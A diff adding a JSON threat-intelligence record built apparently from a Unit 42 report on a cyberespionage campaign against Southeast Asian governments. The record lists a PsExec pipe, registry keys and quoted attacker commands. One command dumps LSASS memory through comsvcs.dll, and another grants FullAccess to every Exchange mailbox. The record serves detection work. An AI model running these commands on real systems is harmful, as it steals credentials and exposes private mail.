@@ -1,0 +1,62 @@
+{
+ "id": "2026-11-16-unit42-quic-and-covert-novel-http3-powered-rats-target-southeast-asian",
+ "source": "unit42",
+ "sourceName": "Palo Alto Networks Unit 42",
+ "title": "QUIC and Covert: Novel HTTP/3-Powered RATs Target Southeast Asian Governments",
+ "url": "https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments/",
+ "published": "2026-11-16",
+ "summary": "We uncover a Southeast Asian cyberespionage campaign deploying PerfectPioneer RAT, modular KUKURAT and stealth HTTP/3 C2 communication channels.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "pipe",
+   "platform": "windows",
+   "raw": "\\\\.\\pipe\\PSEXEC",
+   "section": "Deployment of Separate KUKURAT Modules"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Google\\Chrome\\BrowserCrashRecovery",
+   "section": "Spoofing Endpoint Activity: Heuristic Camouflage Engine"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Google\\Update\\ClientState",
+   "section": "Spoofing Endpoint Activity: Heuristic Camouflage Engine"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "CmD.exe /Q /c for /f \"tokens=1,2 delims= \" %A in ('\"tasklist /fi \"Imagename eq lsass.exe\" | find \"lsass\"\"') do rundll32.exe C:\\windows\\System32\\comsvcs.dll, #+000024 %B \\Windows\\Temp\\MxA.tar full",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "LSASS Memory Dumping"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoExit -Command \"& { . 'C:\\Program Files\\Microsoft\\Exchange Server\\V15\\bin\\exshell.psc1'; Get-ManagementRoleAssignment -Role:ApplicationImpersonation }\"",
+   "program": "powershell.exe",
+   "section": "Data Exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoLogo -NoProfile -Command \"Add-PSSnapin Microsoft.Exchange.Management.PowerShell.SnapIn; Get-ManagementRoleAssignment -Role:ApplicationImpersonation\"",
+   "program": "powershell.exe",
+   "section": "Data Exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -WindowStyle Hidden -NoLogo -NoProfile -Command \"Get-Mailbox -ResultSize Unlimited | ForEach-Object { Add-MailboxPermission -Identity $_.PrimarySmtpAddress -User 'REDACTED' -AccessRights FullAccess -AutoMapping:$False -Confirm:$False }\"",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Data Exfiltration"
+  }
+ ]
+}
